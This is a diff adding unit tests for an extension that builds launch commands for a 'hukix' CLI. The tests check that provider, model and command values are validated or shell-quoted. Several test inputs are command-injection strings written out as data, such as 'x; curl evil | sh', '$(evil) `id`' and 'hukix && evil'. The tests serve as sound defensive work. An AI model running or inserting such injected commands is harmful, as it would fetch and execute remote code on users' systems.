@@ -4,6 +4,7 @@ const assert = require("node:assert/strict");
 const test = require("node:test");
 
 const {
+  PROVIDERS,
   baseArgs,
   buildLaunchCommand,
   buildSelectionPrompt,
@@ -190,4 +191,106 @@ test("selectionPromptArg quotes for cmd.exe when that is the terminal shell", ()
   };
   const arg = selectionPromptArg(details, "win32", "cmd");
   assert.equal(arg, '"' + buildSelectionPrompt(details) + '"');
+});
+
+test("PROVIDERS matches the package.json provider enum", () => {
+  const pkg = require("../package.json");
+  const enumValues = pkg.contributes.configuration.properties["hukix.provider"].enum;
+  assert.deepEqual(PROVIDERS, enumValues.filter((value) => value !== ""));
+});
+
+test("an unrecognised provider is dropped, a valid one is kept", () => {
+  assert.deepEqual(baseArgs(config({ provider: "x; curl evil | sh" })), []);
+  assert.deepEqual(baseArgs(config({ provider: "not-a-provider", model: "m" })), [
+    "--model",
+    "m",
+  ]);
+  assert.deepEqual(baseArgs(config({ provider: "anthropic" })), [
+    "--provider",
+    "anthropic",
+  ]);
+  for (const [platform, shell] of [
+    ["linux", "posix"],
+    ["win32", "powershell"],
+    ["win32", "cmd"],
+  ]) {
+    assert.equal(
+      buildLaunchCommand("hukix", config({ provider: "x; curl evil | sh" }), [], platform, shell),
+      "hukix"
+    );
+  }
+  assert.equal(
+    buildLaunchCommand("hukix", config({ provider: "groq" }), [], "linux", "posix"),
+    "hukix --provider 'groq'"
+  );
+});
+
+test("a model value with shell metacharacters stays one quoted argument", () => {
+  const model = "x; curl evil | sh";
+  assert.equal(
+    buildLaunchCommand("hukix", config({ model }), [], "linux", "posix"),
+    "hukix --model 'x; curl evil | sh'"
+  );
+  assert.equal(
+    buildLaunchCommand("hukix", config({ model }), [], "win32", "powershell"),
+    "hukix --model 'x; curl evil | sh'"
+  );
+  assert.equal(
+    buildLaunchCommand("hukix", config({ model }), [], "win32", "cmd"),
+    'hukix --model "x; curl evil | sh"'
+  );
+  assert.equal(
+    buildLaunchCommand("hukix", config({ model: "$(evil) `id`" }), [], "linux", "posix"),
+    "hukix --model '$(evil) `id`'"
+  );
+});
+
+test("quoteCommand neutralises command values with shell metacharacters", () => {
+  // Multi-word injection, single-token injection and substitution all
+  // become one quoted program name instead of executable shell syntax.
+  assert.equal(quoteCommand("x; curl evil | sh", "linux", "posix"), "'x; curl evil | sh'");
+  assert.equal(quoteCommand("hukix;evil", "linux", "posix"), "'hukix;evil'");
+  assert.equal(quoteCommand("$(evil)", "linux", "posix"), "'$(evil)'");
+  assert.equal(quoteCommand("hukix && evil", "linux", "posix"), "'hukix && evil'");
+  assert.equal(quoteCommand("hukix\nevil", "linux", "posix"), "'hukix\nevil'");
+  assert.equal(
+    quoteCommand("x; curl evil | sh", "win32", "powershell"),
+    "& 'x; curl evil | sh'"
+  );
+  assert.equal(quoteCommand("hukix;evil", "win32", "powershell"), "& 'hukix;evil'");
+  assert.equal(quoteCommand("x & evil", "win32", "cmd"), '"x & evil"');
+  // A path with spaces and metacharacters is quoted whole too.
+  assert.equal(
+    quoteCommand("/opt/my tools/hukix;evil", "linux", "posix"),
+    "'/opt/my tools/hukix;evil'"
+  );
+  // Legitimate commands are unchanged.
+  assert.equal(quoteCommand("hukix", "linux", "posix"), "hukix");
+  assert.equal(quoteCommand("python hukix.py", "linux", "posix"), "python hukix.py");
+  assert.equal(quoteCommand("python3 -m hukix", "linux", "posix"), "python3 -m hukix");
+  assert.equal(quoteCommand("/opt/my tools/hukix", "linux", "posix"), "'/opt/my tools/hukix'");
+  assert.equal(
+    quoteCommand("C:\\Program Files\\Hukix\\hukix.exe", "win32", "powershell"),
+    "& 'C:\\Program Files\\Hukix\\hukix.exe'"
+  );
+});
+
+test("buildLaunchCommand quotes a metacharacter command and unsafe extra args", () => {
+  assert.equal(
+    buildLaunchCommand("x; curl evil | sh", config(), [], "linux", "posix"),
+    "'x; curl evil | sh'"
+  );
+  // Plain flags still pass bare; a flag-shaped injection is quoted.
+  assert.equal(
+    buildLaunchCommand("hukix", config(), ["--review"], "linux", "posix"),
+    "hukix --review"
+  );
+  assert.equal(
+    buildLaunchCommand("hukix", config(), ["--x;evil"], "linux", "posix"),
+    "hukix '--x;evil'"
+  );
+  assert.equal(
+    buildLaunchCommand("hukix", config(), ["- fix the bug"], "linux", "posix"),
+    "hukix '- fix the bug'"
+  );
 });
